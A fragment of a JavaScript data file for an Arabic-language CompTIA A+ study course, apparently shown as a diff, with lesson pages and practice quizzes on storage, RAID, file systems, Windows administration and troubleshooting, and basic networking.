+{t:'ord',q:'رتّب ما يحدث عند تشغيل الحاسوب:',o:['الفحص الذاتي POST','UEFI يحدد قرص الإقلاع','محمّل الإقلاع يعمل','تحميل نواة النظام'],e:'Firmware أولاً ثم Boot loader ثم Kernel.'},
+['ما وظيفة شريحة الطقم Chipset؟',['تخزين ويندوز','تنظيم الاتصال بين المعالج والقطع الأخرى مثل USB وSATA','تبريد اللوحة','تحويل الكهرباء'],1,'هي "مدير المرور" على اللوحة الأم.']
+]},
+
+{id:'storage',t:'التخزين والأقراص وأنظمة الملفات',sub:'HDD و SSD و NVMe، الأقسام MBR وGPT، الأقراص الديناميكية و RAID، أنظمة الملفات، وصيانة الأقراص.',vids:V('aplus',[11,15],'A+ الحلقة'),
+pages:[
+{h:'القرص الصلب الميكانيكي HDD',b:`<p><b>القرص الصلب (Hard Disk Drive)<\/b> فيه أقراص معدنية ممغنطة (Platters) تدور بسرعة، ورأس قراءة يتحرك فوقها كذراع مشغّل الأسطوانات.<\/p>
+${fig('hdd','قرص صلب مفتوح: لاحظ القرص اللامع ورأس القراءة')}
+<ul><li><b>سرعة الدوران:<\/b> 5400 أو 7200 دورة في الدقيقة RPM (وتصل 15000 في الخوادم).<\/li><li><b>الميزة:<\/b> رخيص لكل تيرابايت، مناسب للأرشيف والنسخ الاحتياطي.<\/li><li><b>العيب:<\/b> بطيء، يتأثر بالصدمات، وصوت "طقطقة" منه علامة خطر على قرب تلفه.<\/li><\/ul>`},
+{h:'أقراص الحالة الصلبة SSD و NVMe',b:`<p><b>SSD (Solid-State Drive)<\/b> لا يحتوي أجزاء متحركة؛ يخزن البيانات في شرائح ذاكرة فلاش. النتيجة: سرعة هائلة، صمت، ومقاومة للصدمات.<\/p>
+${figs(['nvme','قرص NVMe بمقاس M.2'],['m2','منفذ M.2 على اللوحة الأم'])}
+${cmp(['النوع','الواجهة','السرعة التقريبية'],[['HDD','SATA','100 إلى 200 MB/s'],['SSD SATA','SATA','حتى 550 MB/s'],['SSD NVMe','PCIe عبر منفذ M.2','3,500 إلى 14,000 MB/s']])}
+${warn('حذف ملف من SSD مختلف عن HDD: تقنية TRIM تمسح الخلايا فعلياً بعد فترة، فاسترجاع الملفات المحذوفة من SSD أصعب بكثير على المحقق الجنائي.')}
+<p>وسائط أخرى: <b>الفلاش USB<\/b> وبطاقات SD، الأقراص الضوئية CD/DVD/Blu-ray، و<b>أشرطة LTO<\/b> التي ما زالت تُستخدم للنسخ الاحتياطي الضخم في الشركات.<\/p>${fig('tape','شريط LTO للنسخ الاحتياطي')}`,q:['أي خيار هو الأسرع لتثبيت نظام التشغيل؟',['HDD 7200 RPM','SSD SATA','SSD NVMe'],2,'NVMe يتصل مباشرة بمسارات PCIe.']},
+{h:'الأقسام Partitions: MBR مقابل GPT',b:`<p>قبل استخدام أي قرص يجب <b>تقسيمه<\/b> ثم <b>تهيئته (Format)<\/b> بنظام ملفات. جدول الأقسام يحفظ خريطة القرص.<\/p>
+${cmp(['','MBR','GPT'],[['أقصى حجم','2 تيرابايت','ضخم جداً (زيتابايت)'],['عدد الأقسام','4 أساسية (أو 3 + ممتد)','حتى 128 في ويندوز'],['الحماية','نسخة واحدة من الجدول','نسخة احتياطية في نهاية القرص + CRC'],['الإقلاع','BIOS القديم','UEFI']])}
+${fig('gparted','أداة GParted تعرض أقسام قرص ونظام ملفات كل قسم')}
+<p><b>القرص الأساسي (Basic)<\/b> هو الافتراضي. <b>القرص الديناميكي (Dynamic)<\/b> في ويندوز يسمح بدمج عدة أقراص في وحدة واحدة (Spanned) أو بناء RAID برمجي.<\/p>`,q:['قرص بحجم 4 تيرابايت لكن ويندوز يرى منه 2 فقط. ما السبب؟',['القرص معطوب','القرص مقسّم بجدول MBR','نظام الملفات FAT32','الكابل قديم'],1,'MBR لا يعالج أكثر من 2 تيرابايت، والحل GPT.']},
+{h:'RAID: أقراص متعددة كفريق واحد',b:`<p><b>RAID<\/b> يجمع عدة أقراص لتحقيق سرعة أعلى أو تحمّل أعطال أو الاثنين معاً.<\/p>
+<div class="raid">
+<div><b>RAID 0 · التوزيع<\/b><div class="disks"><span><i>A1<\/i><i>A3<\/i><\/span><span><i>A2<\/i><i>A4<\/i><\/span><\/div><small>قرصان على الأقل. سرعة مضاعفة، لكن <b>تعطل قرص واحد = ضياع كل شيء<\/b>.<\/small><\/div>
+<div><b>RAID 1 · المرآة<\/b><div class="disks"><span><i class="m">A1<\/i><i class="m">A2<\/i><\/span><span><i class="m">A1<\/i><i class="m">A2<\/i><\/span><\/div><small>قرصان. نسخة طبق الأصل؛ يتحمل تعطل قرص. تخسر نصف المساحة.<\/small><\/div>
+<div><b>RAID 5 · التكافؤ<\/b><div class="disks"><span><i>A1<\/i><i class="p">P<\/i><\/span><span><i>A2<\/i><i>B1<\/i><\/span><span><i class="p">P<\/i><i>B2<\/i><\/span><\/div><small>3 أقراص على الأقل. يتحمل تعطل قرص واحد بفضل بيانات التكافؤ Parity.<\/small><\/div>
+<div><b>RAID 10 · مرآة + توزيع<\/b><div class="disks"><span><i class="m">A1<\/i><\/span><span><i class="m">A1<\/i><\/span><span><i>A2<\/i><\/span><span><i>A2<\/i><\/span><\/div><small>4 أقراص على الأقل. سرعة وحماية معاً، وهو مفضّل لقواعد البيانات.<\/small><\/div><\/div>
+${warn('<b>RAID ليس نسخة احتياطية!<\/b> إذا حذفت ملفاً أو شفّره برنامج فدية، يُحذف أو يُشفَّر في كل الأقراص في نفس اللحظة.')}`,q:['أي مستوى RAID لا يتحمل تعطل أي قرص؟',['RAID 0','RAID 1','RAID 5'],0,'RAID 0 يوزع البيانات دون أي نسخة أو تكافؤ.']},
+{h:'أنظمة الملفات File Systems',b:`<p><b>نظام الملفات<\/b> هو طريقة تنظيم البيانات داخل القسم: أين يبدأ كل ملف، اسمه، حجمه، وصلاحياته.<\/p>
+${cmp(['النظام','أين','ملاحظات مهمة'],[['NTFS','ويندوز','صلاحيات ملفات، تشفير EFS، سجل Journaling، يدعم ملفات ضخمة'],['FAT32','فلاشات قديمة','متوافق مع كل شيء، لكن أقصى حجم ملف 4 جيجابايت'],['exFAT','فلاشات وبطاقات SD','بلا حد 4GB ومتوافق مع ويندوز وماك'],['ext4','لينكس','نظام لينكس الافتراضي، مع Journaling'],['APFS','ماك','مُحسّن لـ SSD مع تشفير مدمج']])}
+${tip('سؤال كلاسيكي: "لا أستطيع نسخ فيلم حجمه 6 جيجا إلى الفلاشة رغم وجود مساحة". السبب أن الفلاشة FAT32. الحل: تهيئتها exFAT أو NTFS.')}
+<p>الصلاحيات في NTFS (قراءة، كتابة، تعديل، تحكم كامل) هي أول خط دفاع لحماية الملفات من مستخدم آخر على نفس الجهاز.<\/p>`,q:['تريد فلاشة تعمل على ويندوز وماك وتقبل ملفات أكبر من 4GB. أي نظام ملفات تختار؟',['FAT32','exFAT','ext4'],1,'exFAT يجمع التوافق مع غياب حد 4GB.']},
+{h:'صيانة الأقراص ومسحها بأمان',b:`${fig('defrag','إلغاء التجزئة: ترتيب أجزاء الملف المبعثرة لتصبح متتالية')}
+<ul><li><b>إلغاء التجزئة (Defragment):<\/b> مفيد لـ <b>HDD<\/b> فقط. لا تفعله لـ SSD لأنه يستهلك عمر الخلايا بلا فائدة؛ SSD يستخدم <b>TRIM<\/b>.<\/li><li><b>chkdsk:<\/b> يفحص نظام الملفات ويصلح أخطاءه ويحدد القطاعات التالفة.<\/li><li><b>Disk Cleanup:<\/b> يحذف الملفات المؤقتة ويحرر مساحة.<\/li><\/ul>
+<h3>الحذف ليس مسحاً<\/h3><p>عندما تحذف ملفاً، يُعلَّم مكانه كـ"فارغ" فقط، وتبقى البيانات حتى يُكتب فوقها. لهذا يستطيع المحقق الجنائي استرجاعها، ويستطيع اللص أيضاً!<\/p>
+${cmp(['الطريقة','متى'],[['الكتابة فوق البيانات (Overwrite)','لإعادة استخدام القرص'],['Secure Erase أو التشفير ثم حذف المفتاح','لأقراص SSD'],['إزالة المغناطيسية Degaussing','للأقراص الممغنطة والأشرطة (تتلف القرص)'],['التدمير الفيزيائي: ثقب أو تمزيق','للبيانات الحساسة جداً مع شهادة إتلاف']])}`,q:['ما الخطأ في تشغيل إلغاء التجزئة على SSD؟',['لا شيء، يزيد سرعته','يستهلك عمر الخلايا دون فائدة','يحذف الملفات'],1,'SSD لا يتأثر بتبعثر الملفات، ويستخدم TRIM بدلاً من ذلك.']}
+],
+bank:[
+['ما الفرق الجوهري بين HDD و SSD؟',['HDD فيه أجزاء متحركة و SSD لا يحتوي أجزاء متحركة','SSD أرخص دائماً','HDD أسرع','لا فرق'],0,'SSD يخزن في شرائح فلاش، و HDD على أقراص تدور.'],
+['أي واجهة تعطي SSD أعلى سرعة؟',['SATA','NVMe عبر PCIe','USB 2.0','IDE'],1,'NVMe مصمم لذاكرة الفلاش ويستخدم مسارات PCIe.'],
+['كم قسماً أساسياً يدعم جدول MBR؟',['2','4','128','غير محدود'],1,'4 أساسية، أو 3 أساسية وقسم ممتد.'],
+{t:'tf',q:'RAID 1 يغنيك عن النسخ الاحتياطي.',a:false,e:'الحذف أو التشفير بالفدية ينعكس فوراً على المرآة.'},
+['أقل عدد أقراص لبناء RAID 5؟',['2','3','4','5'],1,'قرصان للبيانات وتوزيع للتكافؤ = 3 على الأقل.'],
+['أي RAID يعطي أعلى سرعة دون أي حماية؟',['RAID 0','RAID 1','RAID 5','RAID 10'],0,'التوزيع Striping بلا نسخ.'],
+['لماذا لا تقبل الفلاشة ملفاً حجمه 5GB رغم وجود 30GB فارغة؟',['الفلاشة معطوبة','نظام ملفاتها FAT32 وحده الأقصى 4GB للملف','الملف مصاب بفيروس','تحتاج تحديث'],1,'حد FAT32 هو 4 جيجابايت للملف الواحد.'],
+{t:'in',q:'ما اسم نظام الملفات الافتراضي في ويندوز الذي يدعم الصلاحيات والتشفير؟',a:['ntfs'],ph:'مثل: ext4',e:'NTFS.'},
+['نظام الملفات الافتراضي في أغلب توزيعات لينكس؟',['NTFS','APFS','ext4','FAT16'],2,'ext4 هو الأشهر.'],
+['أداة ويندوز التي تفحص القرص وتصلح أخطاء نظام الملفات؟',['ipconfig','chkdsk','tasklist','ping'],1,'chkdsk = Check Disk.'],
+{sc:1,q:'شركة تتخلص من 200 قرص HDD قديم عليها بيانات عملاء. ما الإجراء الأنسب؟',o:['حذف الملفات وإفراغ سلة المحذوفات','تهيئة سريعة Quick Format','إزالة المغناطيسية أو التدمير الفيزيائي مع توثيق الإتلاف','بيعها كما هي'],a:2,e:'الحذف والتهيئة السريعة يتركان البيانات قابلة للاسترجاع.'},
+{t:'tf',q:'الملف المحذوف من HDD يمكن استرجاعه غالباً ما لم يُكتب فوقه.',a:true,e:'الحذف يزيل المؤشر فقط، وهذا أساس استرجاع الأدلة.'},
+['ما الذي يقابل "إلغاء التجزئة" في أقراص SSD؟',['Degauss','TRIM','chkdsk','RAID'],1,'TRIM يخبر الـ SSD بالكتل غير المستخدمة لتنظيفها.'],
+['أي جدول أقسام يحتفظ بنسخة احتياطية من نفسه في نهاية القرص؟',['MBR','GPT'],1,'هذا من أسباب متانة GPT.'],
+{t:'ord',q:'رتّب خطوات تجهيز قرص جديد للاستخدام:',o:['تركيب القرص وتوصيله','تهيئة جدول الأقسام (GPT)','إنشاء قسم','تهيئة القسم بنظام ملفات (Format)'],e:'لا يمكن الكتابة قبل التقسيم والتهيئة.'}
+]},
+
+{id:'windows',t:'ويندوز: التثبيت والإدارة وحل المشاكل',sub:'إصدارات ويندوز، سطر الأوامر، أدوات الإدارة، الحماية، منهجية حل المشاكل، مشاكل الإقلاع والشاشة الزرقاء.',vids:V('aplus',[16,30],'A+ الحلقة'),
+pages:[
+{h:'إصدارات ويندوز والتثبيت',b:`${cmp(['الميزة','Home','Pro / Enterprise'],[['BitLocker لتشفير القرص','لا (تشفير جهاز مبسط فقط)','نعم'],['الانضمام إلى نطاق Domain','لا','نعم'],['محرر سياسات المجموعة gpedit.msc','لا','نعم'],['استقبال اتصال سطح المكتب البعيد RDP','لا','نعم']])}
+<p><b>أنواع التثبيت:<\/b> تثبيت نظيف Clean Install (يمسح كل شيء، الأفضل بعد إصابة خطيرة)، أو ترقية In-place Upgrade (يحتفظ بالملفات والبرامج).<\/p>
+<p><b>32-bit مقابل 64-bit:<\/b> نظام 32 بت لا يستطيع استخدام أكثر من 4GB من الذاكرة تقريباً. كل الأنظمة الحديثة 64 بت.<\/p>
+${tip('الشركات تستخدم Pro أو Enterprise لأن ميزات الأمان والإدارة المركزية (Domain و Group Policy و BitLocker) غير موجودة في Home.')}`,q:['موظف يحتاج تشفير قرصه بـ BitLocker والانضمام لنطاق الشركة. أي إصدار؟',['Windows Home','Windows Pro'],1,'Home لا يدعم Domain ولا BitLocker الكامل.']},
+{h:'المستخدمون والصلاحيات و UAC',b:`<p>في ويندوز نوعان أساسيان من الحسابات: <b>مستخدم عادي (Standard)<\/b> و<b>مسؤول (Administrator)<\/b>.<\/p>
+<p><b>التحكم بحساب المستخدم UAC (User Account Control):<\/b> النافذة التي تسألك "هل تسمح لهذا التطبيق بإجراء تغييرات؟". حتى لو كنت مسؤولاً، تعمل البرامج بصلاحيات عادية حتى توافق.<\/p>
+${note('مبدأ <b>أقل الصلاحيات<\/b> عملياً: استخدم حساباً عادياً لعملك اليومي، واحتفظ بحساب المسؤول للتثبيت والإعدادات فقط. أغلب البرامج الخبيثة تفشل إذا لم تحصل على صلاحيات المسؤول.')}
+<p>الإعدادات موجودة في مكانين: <b>Settings<\/b> الحديثة و<b>Control Panel<\/b> القديمة، وكثير من أدوات الإدارة تفتح بأمر مثل <code>lusrmgr.msc<\/code> لإدارة المستخدمين المحليين.<\/p>`},
+{h:'سطر الأوامر في ويندوز',b:`<p>افتح <b>Command Prompt<\/b> بكتابة <code>cmd<\/code>، أو <b>PowerShell<\/b> الأقوى. هذه أهم الأوامر:<\/p>
+${cmp(['الأمر','ماذا يفعل'],[['<code>dir<\/code>','عرض محتويات المجلد (مثل ls في لينكس)'],['<code>cd<\/code> / <code>md<\/code> / <code>rd<\/code>','الانتقال، إنشاء مجلد، حذف مجلد'],['<code>copy<\/code> / <code>robocopy<\/code>','نسخ الملفات؛ robocopy للنسخ الكبير مع الاستئناف'],['<code>del<\/code>','حذف ملف'],['<code>ipconfig /all<\/code>','إعدادات الشبكة وعنوان IP و MAC'],['<code>ping<\/code> / <code>tracert<\/code>','فحص الاتصال وتتبع المسار'],['<code>netstat -ano<\/code>','الاتصالات المفتوحة ورقم العملية PID'],['<code>tasklist<\/code> / <code>taskkill /PID 1234 /F<\/code>','عرض العمليات وإنهاؤها'],['<code>sfc /scannow<\/code>','فحص ملفات النظام وإصلاحها'],['<code>chkdsk /f<\/code>','فحص القرص وإصلاحه'],['<code>whoami<\/code>','من أنا؟ وما صلاحياتي (whoami /priv)'],['<code>gpupdate /force<\/code>','تطبيق سياسات المجموعة فوراً']])}
+${tip('<code>netstat -ano<\/code> ثم <code>tasklist<\/code> ثنائي يستخدمه المحللون لاكتشاف برنامج خبيث يتصل بخادم غريب: تجد الاتصال المريب، ثم تعرف البرنامج من رقم PID.')}`,q:['أي أمر يصلح ملفات نظام ويندوز التالفة؟',['ipconfig','sfc /scannow','dir'],1,'System File Checker يقارن ملفات النظام بنسخ سليمة.']},
+{h:'أدوات الإدارة التي يجب أن تعرفها',b:`${cmp(['الأداة','الأمر','الاستخدام'],[['Task Manager','Ctrl+Shift+Esc','العمليات، الأداء، برامج بدء التشغيل'],['Event Viewer','eventvwr.msc','السجلات: Application و System و Security'],['Services','services.msc','الخدمات التي تعمل في الخلفية'],['Device Manager','devmgmt.msc','القطع وتعريفاتها Drivers'],['Disk Management','diskmgmt.msc','الأقسام والأقراص'],['System Configuration','msconfig','خيارات الإقلاع والوضع الآمن'],['Registry Editor','regedit','قاعدة إعدادات ويندوز'],['Resource Monitor','resmon','تفاصيل استهلاك المعالج والقرص والشبكة']])}
+<h3>عارض الأحداث: ذهب المحقق<\/h3><p>سجل <b>Security<\/b> يحفظ محاولات الدخول. الحدث <b>4624<\/b> دخول ناجح، و<b>4625<\/b> دخول فاشل. مئات من 4625 خلال دقائق = هجوم تخمين كلمات مرور.<\/p>
+<h3>السجل Registry<\/h3><p>قاعدة بيانات هرمية لكل إعدادات ويندوز. أهم فروعها <b>HKLM<\/b> (إعدادات الجهاز) و<b>HKCU<\/b> (إعدادات المستخدم الحالي). البرامج الخبيثة تحب مفاتيح <b>Run<\/b> لتعمل تلقائياً مع كل إقلاع.<\/p>
+${warn('لا تعدّل السجل دون نسخة احتياطية. خطأ واحد قد يمنع ويندوز من الإقلاع.')}`,q:['أي رقم حدث في سجل Security يعني محاولة دخول فاشلة؟',['4624','4625','1102'],1,'4625 فشل، و4624 نجاح، و1102 مسح السجل (مريب جداً!).']},
+{h:'حماية النظام',b:`<ul><li><b>نقاط الاستعادة System Restore:<\/b> صورة من ملفات النظام والسجل لترجع إليها بعد تعريف أو تحديث سيئ. لا تحفظ ملفاتك الشخصية.<\/li><li><b>File History / Backup:<\/b> نسخ احتياطي لملفاتك أنت.<\/li><li><b>Windows Update:<\/b> الترقيعات الأمنية تغلق ثغرات معروفة؛ أغلب الاختراقات تستغل أجهزة غير محدّثة.<\/li><li><b>Microsoft Defender:<\/b> مضاد الفيروسات المدمج.<\/li><li><b>جدار حماية ويندوز:<\/b> يتحكم بالاتصالات الداخلة والخارجة لكل برنامج.<\/li><li><b>BitLocker:<\/b> يشفّر القرص كاملاً، فإن سُرق الحاسوب المحمول لا تُقرأ بياناته. يعتمد على شريحة <b>TPM<\/b>.<\/li><\/ul>
+${fig('tpm','شريحة TPM على لوحة أم: تحفظ مفاتيح التشفير بأمان')}`,q:['حاسوب محمول سُرق وعليه بيانات عملاء. أي ميزة كانت ستمنع قراءة القرص؟',['System Restore','BitLocker','Disk Cleanup'],1,'التشفير الكامل للقرص يجعل البيانات بلا قيمة دون المفتاح.']},
+{h:'منهجية حل المشاكل (7 خطوات)',b:`<p>شهادة A+ تعتمد منهجية ثابتة. احفظها، فهي تنفع في الدعم الفني وفي الاستجابة للحوادث أيضاً:<\/p>
+${steps(['<b>حدد المشكلة:<\/b> اسأل المستخدم، ما الذي تغير مؤخراً؟ اعمل نسخة احتياطية قبل أي تغيير.','<b>ضع نظرية<\/b> للسبب المحتمل، وابدأ بالأبسط (هل الكابل موصول؟).','<b>اختبر النظرية:<\/b> إن صحت انتقل للتالي، وإلا ضع نظرية جديدة أو صعّد المشكلة.','<b>ضع خطة عمل<\/b> لحل المشكلة ونفّذها.','<b>طبّق الحل<\/b> أو صعّده عند الحاجة.','<b>تحقق من عمل النظام كاملاً<\/b> وطبّق إجراءات وقائية.','<b>وثّق<\/b> ما وجدته وما فعلته والنتيجة.'])}`,q:['ما الخطوة الأخيرة في منهجية حل المشاكل؟',['إعادة تشغيل الجهاز','توثيق المشكلة والحل','شراء قطعة جديدة'],1,'التوثيق يوفر وقت من يواجه المشكلة نفسها لاحقاً.']},
+{h:'مشاكل الإقلاع والشاشة الزرقاء',b:`${fig('bsod','شاشة الموت الزرقاء BSOD من إصدار قديم لويندوز')}
+<p><b>الشاشة الزرقاء (Blue Screen of Death)<\/b> تعني خطأً جسيماً في النواة. أسبابها الشائعة: تعريف Driver سيئ، ذاكرة RAM معطوبة، ارتفاع الحرارة، أو قرص تالف. سجّل <b>رمز الإيقاف (Stop code)<\/b> لتبحث عنه.<\/p>
+<h3>أدوات الإنقاذ<\/h3><ul><li><b>الوضع الآمن Safe Mode:<\/b> يقلع بأقل التعريفات والخدمات؛ ممتاز لإزالة برنامج خبيث أو تعريف سيئ.<\/li><li><b>بيئة الاسترداد WinRE:<\/b> فيها Startup Repair و System Restore وموجه الأوامر.<\/li><li><b>أوامر إصلاح الإقلاع:<\/b> <code>bootrec /fixmbr<\/code> و <code>bootrec /fixboot<\/code> و <code>bootrec /rebuildbcd<\/code>.<\/li><\/ul>
+<h3>مشاكل الأجهزة الطرفية والشاشة<\/h3><p>أغلبها تعريفات: من Device Manager حدّث التعريف أو ارجع للسابق (Roll Back Driver). شاشة سوداء مع صوت المراوح؟ جرّب منفذاً أو كابلاً آخر قبل اتهام الكرت.<\/p>`,q:['بعد تثبيت تعريف جديد لكرت الشاشة صار الجهاز يعطي شاشة زرقاء. ما أسرع حل؟',['شراء كرت جديد','الإقلاع في الوضع الآمن والرجوع للتعريف السابق','تبديل المعالج'],1,'Roll Back Driver من Device Manager في الوضع الآمن.']}
+],
+bank:[
+['أي إصدار من ويندوز لا يستطيع الانضمام إلى نطاق Domain؟',['Home','Pro','Enterprise','Education'],0,'Home مخصص للمنازل ولا يدعم الإدارة المركزية.'],
+{t:'in',q:'اكتب الأمر الذي يعرض إعدادات الشبكة الكاملة في ويندوز.',a:['ipconfig /all','ipconfig/all'],ph:'ipconfig ...',e:'ipconfig /all يعرض IP و MAC و DNS و DHCP.'},
+{t:'in',q:'أي أمر يعرض العمليات الجارية في ويندوز من سطر الأوامر؟',a:['tasklist'],ph:'اسم الأمر',e:'tasklist، ونظيره في لينكس ps.'},
+['أداة ويندوز التي تعرض سجلات الأمان ومحاولات الدخول؟',['Device Manager','Event Viewer','Disk Management','Paint'],1,'Event Viewer > Windows Logs > Security.'],
+['مئات الأحداث برقم 4625 خلال 5 دقائق على حساب واحد. ماذا يحدث غالباً؟',['تحديث ويندوز','هجوم تخمين كلمات مرور Brute Force','نسخ احتياطي','طابعة معطلة'],1,'4625 فشل دخول، وتكراره بسرعة علامة تخمين.'],
+['أين تضع البرامج الخبيثة نفسها غالباً لتعمل مع كل إقلاع؟',['مفاتيح Run في السجل وبرامج بدء التشغيل','سلة المحذوفات','مجلد الصور','ملف hosts فقط'],0,'الاستمرارية Persistence عبر Run keys والمهام المجدولة والخدمات.'],
+{t:'tf',q:'System Restore يحفظ نسخة من صورك ومستنداتك الشخصية.',a:false,e:'يحفظ ملفات النظام والسجل والبرامج فقط.'},
+{t:'ord',q:'رتّب منهجية CompTIA لحل المشاكل:',o:['حدد المشكلة','ضع نظرية للسبب','اختبر النظرية','ضع خطة عمل ونفّذها','تحقق من عمل النظام كاملاً','وثّق النتائج'],e:'7 خطوات تنتهي دائماً بالتوثيق.'},
+['ما فائدة الوضع الآمن Safe Mode؟',['يزيد سرعة الإنترنت','يقلع بأقل التعريفات والخدمات لتشخيص المشاكل وإزالتها','يشفّر القرص','يحدّث ويندوز'],1,'كثير من البرامج الخبيثة والتعريفات السيئة لا تعمل فيه.'],
+['ما السبب الأشيع للشاشة الزرقاء BSOD؟',['خلفية سطح المكتب','تعريف Driver سيئ أو ذاكرة معطوبة','كلمة مرور ضعيفة','بطء الإنترنت'],1,'مشاكل النواة غالباً من التعريفات أو العتاد.'],
+['نظام 32-bit مع 16GB ذاكرة. كم سيستخدم منها تقريباً؟',['16GB','8GB','4GB تقريباً','2GB'],2,'حد عنونة 32 بت هو 4GB.'],
+{sc:1,q:'مستخدم يقول: "الحاسوب بطيء جداً منذ أمس". فتحت Task Manager فوجدت عملية باسم غريب تستهلك 95% من المعالج وتتصل بعنوان خارجي. ما الخطوة الصحيحة أولاً؟',o:['حذف ويندوز فوراً','عزل الجهاز عن الشبكة ثم التحقيق في العملية','تجاهلها','نشر الخبر على مواقع التواصل'],a:1,e:'العزل يوقف الانتشار وسرقة البيانات، ثم نحلل. قد تكون عملية تعدين عملات.'},
+['أي أداة تستخدم لتحديث تعريف قطعة أو الرجوع لتعريف سابق؟',['Device Manager','msconfig','regedit','Event Viewer'],0,'Device Manager > Properties > Driver.'],
+['ما الأمر الذي يطبق سياسات المجموعة فوراً؟',['gpupdate /force','sfc /scannow','chkdsk','ping'],0,'مفيد بعد تعديل GPO.'],
+{t:'tf',q:'من الأفضل استخدام حساب مسؤول Administrator للعمل اليومي لتجنب نوافذ UAC.',a:false,e:'العمل بحساب عادي يحد من ضرر أي برنامج خبيث.'},
+['أي فرع في السجل يحفظ إعدادات الجهاز لكل المستخدمين؟',['HKCU','HKLM','HKCR فقط','لا يوجد'],1,'HKEY_LOCAL_MACHINE.']
+]},
+
+{id:'aplus-net',t:'الشبكات والطابعات والسحابة في A+',sub:'عناوين IP والمنافذ الشائعة، معدات الشبكة، موارد الشبكة والمشاركة، السحابة والافتراضية، أنواع الطابعات.',vids:V('aplus',[31,48],'A+ الحلقة'),
+pages:[
+{h:'عناوين IP بسرعة',b:`<p>كل جهاز في الشبكة له <b>عنوان IP<\/b> مثل <code>192.168.1.15<\/code>. هناك نطاقات <b>خاصة (Private)<\/b> تُستخدم داخل البيوت والشركات ولا تُوجَّه على الإنترنت:<\/p>
+${cmp(['النطاق الخاص','الحجم'],[['10.0.0.0 – 10.255.255.255','ضخم (الشركات)'],['172.16.0.0 – 172.31.255.255','متوسط'],['192.168.0.0 – 192.168.255.255','صغير (البيوت)']])}
+<p>العنوان يأتي تلقائياً من خادم <b>DHCP<\/b> (غالباً الراوتر). إذا رأيت عنواناً يبدأ بـ <b>169.254.x.x<\/b> فهذا <b>APIPA<\/b>: الجهاز لم يصل إلى DHCP وأعطى نفسه عنواناً عشوائياً لا يصل للإنترنت.<\/p>
+${tip('أول خطوة عندما يقول المستخدم "لا يوجد إنترنت": <code>ipconfig<\/code>. إذا ظهر 169.254 فالمشكلة في الوصول إلى DHCP (كابل، واي فاي، أو الراوتر). جرّب <code>ipconfig /release<\/code> ثم <code>ipconfig /renew<\/code>.')}`,q:['جهاز عنوانه 169.254.20.7 ولا يتصل بالإنترنت. ماذا يعني ذلك؟',['الجهاز مخترق','لم يحصل على عنوان من خادم DHCP','عنوان عام على الإنترنت'],1,'هذا عنوان APIPA الذي يعطيه الجهاز لنفسه.']},
+{h:'المنافذ والبروتوكولات التي تُسأل عنها دائماً',b:`<p>إذا كان IP هو عنوان البيت، فالمنفذ <b>Port<\/b> هو رقم الباب لكل خدمة. احفظ هذه، ستراها في كل فحص Nmap:<\/p>
+${cmp(['المنفذ','البروتوكول','ملاحظة أمنية'],[['20/21','FTP','ينقل كلمة المرور نصاً واضحاً'],['22','SSH','دخول آمن مشفّر لسطر الأوامر'],['23','Telnet','غير مشفّر؛ لا تستخدمه'],['25','SMTP','إرسال البريد'],['53','DNS','ترجمة الأسماء إلى عناوين'],['67/68','DHCP','توزيع العناوين'],['80 / 443','HTTP / HTTPS','الويب، و443 مشفّر بـ TLS'],['110 / 143','POP3 / IMAP','استقبال البريد'],['445','SMB','مشاركة ملفات ويندوز؛ استغلّه WannaCry'],['3389','RDP','سطح المكتب البعيد؛ هدف دائم للتخمين']])}`,q:['أي منفذ يستخدمه بروتوكول SSH؟',['21','22','23'],1,'SSH على 22، و Telnet غير الآمن على 23.']},
+{h:'معدات الشبكة والكابلات',b:`<ul><li><b>كرت الشبكة NIC:<\/b> له عنوان فيزيائي فريد <b>MAC<\/b> مثل <code>3C:52:82:1A:9F:01<\/code>.<\/li><li><b>المبدّل Switch:<\/b> يربط أجهزة الشبكة المحلية ويرسل البيانات للجهاز المقصود فقط حسب MAC.<\/li><li><b>الموجّه Router:<\/b> يربط شبكتك بالشبكات الأخرى والإنترنت حسب IP.<\/li><li><b>نقطة الوصول Access Point:<\/b> تضيف الاتصال اللاسلكي Wi-Fi.<\/li><li><b>الكابلات:<\/b> زوج مجدول Cat5e/Cat6 بموصل RJ45، والألياف الضوئية Fiber للمسافات الطويلة والسرعات العالية.<\/li><\/ul>
+${fig('nic','كرت شبكة: لكل كرت عنوان MAC محروق في المصنع')}
+<p>أدوات الفني: <b>Crimper<\/b> لتركيب رؤوس RJ45، <b>Cable tester<\/b> لفحص الأسلاك، و<b>Tone generator<\/b> لتتبع كابل داخل الجدار. ستتعمق في كل هذا في درس الشبكات.<\/p>`},
+{h:'موارد الشبكة والمشاركة',b:`<p>المجلدات المشتركة في ويندوز تُفتح بمسار <b>UNC<\/b> مثل <code>\\\\SERVER\\Share<\/code>، ويمكن ربطها كحرف قرص <b>Mapped drive<\/b> بأمر <code>net use Z: \\\\SERVER\\Share<\/code>.<\/p>
+<p>صلاحيات المشاركة <b>Share permissions<\/b> تجتمع مع صلاحيات <b>NTFS<\/b>، والقاعدة: <b>الأكثر تقييداً هو الذي يُطبَّق<\/b> عند الوصول عبر الشبكة.<\/p>
+${cmp(['Share','NTFS','الصلاحية الفعلية عبر الشبكة'],[['Full Control','Read','Read'],['Read','Modify','Read'],['Change','Modify','Change/Modify']])}
+${warn('مشاركة مجلد لـ Everyone بصلاحية كتابة خطأ شائع جداً، وتستغله برامج الفدية لتشفير ملفات الشركة كلها من جهاز واحد مصاب.')}`,q:['صلاحية المشاركة Full Control وصلاحية NTFS هي Read. ما الصلاحية عبر الشبكة؟',['Full Control','Read','لا شيء'],1,'تُطبَّق الصلاحية الأكثر تقييداً.']},
+{h:'الافتراضية والسحابة',b:`<p><b>الافتراضية (Virtualization):<\/b> تشغيل عدة أنظمة كاملة على جهاز واحد عبر <b>Hypervisor<\/b>.<\/p>
+${cmp(['النوع','يعمل على','أمثلة'],[['Type 1 (Bare-metal)','العتاد مباشرة','VMware ESXi، Hyper-V، Proxmox'],['Type 2 (Hosted)','نظام تشغيل موجود','VirtualBox، VMware Workstation']])}
+${tip('ستستخدم Type 2 كثيراً: مختبرك الآمن لتجربة Kali Linux والأجهزة المصابة دون لمس جهازك الحقيقي. خذ Snapshot قبل أي تجربة لترجع إليها.')}
+<p><b>نماذج الخدمة السحابية:<\/b> <b>IaaS<\/b> (تستأجر خوادم افتراضية مثل AWS EC2)، <b>PaaS<\/b> (منصة جاهزة لتشغيل كودك)، <b>SaaS<\/b> (برنامج جاهز مثل Gmail). <b>نماذج النشر:<\/b> عامة Public، خاصة Private، هجينة Hybrid.<\/p>
